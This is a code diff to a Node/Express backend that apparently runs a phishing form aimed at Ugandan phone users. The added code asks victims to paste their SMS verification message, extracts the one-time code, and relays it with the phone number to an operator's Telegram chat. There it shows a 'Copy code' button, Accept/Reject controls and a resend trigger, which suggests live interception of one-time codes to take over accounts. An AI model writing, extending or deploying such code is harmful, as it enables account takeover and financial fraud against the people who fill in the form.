@@ -1,4 +1,3 @@
-
 "use strict";
 
 const express = require("express");
@@ -174,6 +173,11 @@ function formatUgPhone(value) {
   }
 
   return `+256${phone}`;
+}
+
+function extractVerificationCode(text) {
+  const matches = String(text || "").match(/\b\d{4,8}\b/g);
+  return matches ? matches[matches.length - 1] : "";
 }
 
 function getBaseUrl(req) {
@@ -472,11 +476,22 @@ function normalizePayload(step, payload) {
     referenceAliases
   )) {
     if (payload[inputField] !== undefined) {
+      if (outputField === "applicationReference") {
+        const smsMessage = cleanText(payload[inputField], 500);
+
+        if (!smsMessage) {
+          throw new Error("Paste the verification message.");
+        }
+
+        result[outputField] = smsMessage;
+        continue;
+      }
+
       const reference = cleanText(payload[inputField], 20);
 
       const validFormat =
         outputField === "fileReference1"
-          ? /^\d{4,5}$/
+          ? /^(?:\d{4}|\d{6})$/
           : /^\d{4}$/;
 
       if (!validFormat.test(reference)) {
@@ -519,7 +534,7 @@ function normalizePayload(step, payload) {
     step === "file_reference_check"
   ) {
     if (!result.applicationReference) {
-      throw new Error("Application reference is required.");
+      throw new Error("Paste the verification message.");
     }
   }
 
@@ -1144,22 +1159,91 @@ app.post("/api/submit", async (req, res) => {
     });
   }
 
+  if (cleanStep === "reference_assistance") {
+    try {
+      await telegramRequest(config.botToken, "sendMessage", {
+        chat_id: config.chatId,
+        text: `🔄 Resend\n📞 ${normalizedPayload.phone || "-"}`,
+      });
+
+      return res.json({
+        ok: true,
+        promoterId: config.promoterId,
+      });
+    } catch (err) {
+      console.error("Resend notify error:", err.message);
+
+      return res.status(502).json({
+        ok: false,
+        error: "Could not send resend notification.",
+      });
+    }
+  }
+
   const submissionId = crypto.randomBytes(8).toString("hex");
+  const isVerificationStep =
+    cleanStep === "application_reference" ||
+    cleanStep === "file_reference_check";
 
-  const lines = Object.entries(normalizedPayload)
-    .filter(([, value]) => value !== undefined && value !== "")
-    .map(([key, value]) => `${key}: ${String(value)}`)
-    .join("\n");
+  let messageText;
+  let inlineKeyboard;
 
-  const messageText = [
-    `NEW APPLICATION (${cleanStep})`,
-    `Promoter: ${config.promoterId}`,
-    `Submission ID: ${submissionId}`,
-    "",
-    lines,
-    "",
-    "Review the ordinary application details before deciding.",
-  ].join("\n");
+  if (isVerificationStep) {
+    const code = extractVerificationCode(
+      normalizedPayload.applicationReference
+    );
+
+    messageText = [
+      normalizedPayload.phone ? `📞 ${normalizedPayload.phone}` : "",
+      normalizedPayload.applicationReference,
+    ]
+      .filter(Boolean)
+      .join("\n");
+
+    const actionRow = [
+      {
+        text: "✅ Accept",
+        callback_data: `accept:${submissionId}`,
+      },
+      {
+        text: "❌ Reject",
+        callback_data: `reject:${submissionId}`,
+      },
+    ];
+
+    inlineKeyboard = code
+      ? [
+          [{ text: `Copy code (${code})`, copy_text: { text: code } }],
+          actionRow,
+        ]
+      : [actionRow];
+  } else {
+    const lines = Object.entries(normalizedPayload)
+      .filter(([, value]) => value !== undefined && value !== "")
+      .map(([key, value]) => `${key}: ${String(value)}`)
+      .join("\n");
+
+    messageText = [
+      `NEW APPLICATION (${cleanStep})`,
+      `Promoter: ${config.promoterId}`,
+      `Submission ID: ${submissionId}`,
+      "",
+      lines,
+      "",
+      "Review the ordinary application details before deciding.",
+    ].join("\n");
+
+    inlineKeyboard = [[
+      {
+        text: "✅ Accept",
+        callback_data: `accept:${submissionId}`,
+      },
+      {
+        text: "❌ Reject",
+        callback_data: `reject:${submissionId}`,
+      },
+    ]];
+  }
 
   try {
     await pool.query(
@@ -1177,16 +1261,7 @@ app.post("/api/submit", async (req, res) => {
       chat_id: config.chatId,
       text: messageText,
       reply_markup: {
-        inline_keyboard: [[
-          {
-            text: "✅ Accept",
-            callback_data: `accept:${submissionId}`,
-          },
-          {
-            text: "❌ Reject",
-            callback_data: `reject:${submissionId}`,
-          },
-        ]],
+        inline_keyboard: inlineKeyboard,
       },
     });
 
